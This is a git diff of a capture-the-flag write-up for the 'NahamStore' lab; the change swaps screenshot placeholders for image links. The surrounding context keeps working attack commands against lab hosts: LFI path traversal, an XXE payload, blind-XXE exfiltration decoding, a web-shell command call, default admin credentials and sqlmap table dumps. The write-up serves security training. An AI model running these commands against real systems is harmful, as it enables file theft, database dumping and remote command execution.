@@ -447,7 +447,7 @@ The image loader at `/product/picture/?file=` reads files off disk. It strips `.
 curl -s "http://nahamstore.thm/product/picture/?file=....//....//....//....//....//lfi/flag.txt"
 ```
 
-[SCREEN01]
+<img width="827" height="64" alt="SCREEN01" src="https://github.com/user-attachments/assets/6b811dc4-d083-4bfe-8996-15393512389c" />
 
 ---
 
@@ -512,7 +512,7 @@ curl -s -X POST "http://stock.nahamstore.thm/product/1?xml" \
 <data><X-Token>&xxe;</X-Token></data>'
 ```
 
-[SCREEN01]
+<img width="702" height="165" alt="SCREEN02" src="https://github.com/user-attachments/assets/8ac96019-38fe-44f4-b037-d0f9813176c5" />
 
 ### Blind XXE Flag
 
@@ -561,7 +561,7 @@ GET /e2Q2YjIyY2IzZTM3YmVmMzJkODAwMTA1YjExMTA3ZDhmfQo= HTTP/1.0" 404
 echo "e2Q2YjIyY2IzZTM3YmVmMzJkODAwMTA1YjExMTA3ZDhmfQo=" | base64 -d
 ```
 
-[SCREEN03]
+<img width="923" height="137" alt="SCREEN03" src="https://github.com/user-attachments/assets/1b95f056-a778-4359-9395-5cefb885ae1a" />
 
 ---
 
@@ -591,7 +591,7 @@ http://nahamstore.thm:8000/admin/login     admin : admin
 curl -s "http://marketing.nahamstore.thm/09c2afcff60bb4dd3af7c5c5d74a482f?cmd=cat%20/flag.txt"
 ```
 
-[SCREEN04]
+<img width="1162" height="150" alt="SCREEN04" src="https://github.com/user-attachments/assets/940149ee-f547-425b-95cb-a736c1833208" />
 
 ---
 
@@ -645,7 +645,7 @@ Decode the `?f=` value from the listener log.
 echo 'ezkzMTI1ZTJhODQ1YTM4YzNlMTUzMWY3MmMyNTBlNjc2fQo=' | base64 -d
 ```
 
-[SCREEN05]
+<img width="960" height="224" alt="SCREEN05" src="https://github.com/user-attachments/assets/aa90dbf6-54eb-490e-b406-c5bf52b73227" />
 
 ---
 
@@ -662,7 +662,7 @@ sqlmap -u "http://nahamstore.thm/product?id=1" -p id --batch --dbms=mysql
 sqlmap -u "http://nahamstore.thm/product?id=1" -p id --batch --dbms=mysql --dump -T sqli_one -C flag
 ```
 
-[SCREEN06]
+<img width="817" height="142" alt="SCREEN06" src="https://github.com/user-attachments/assets/eac0c8c2-f977-4b73-8108-2475d382722a" />
 
 ---
 
@@ -678,4 +678,4 @@ sqlmap -u "http://nahamstore.thm/returns" \
   -D nahamstore -T sqli_two -C flag --dump
 ```
 
-[SCREEN07]
+<img width="887" height="192" alt="SCREEN07" src="https://github.com/user-attachments/assets/506bef9b-5b03-43b7-8a11-2f307e6913ed" />
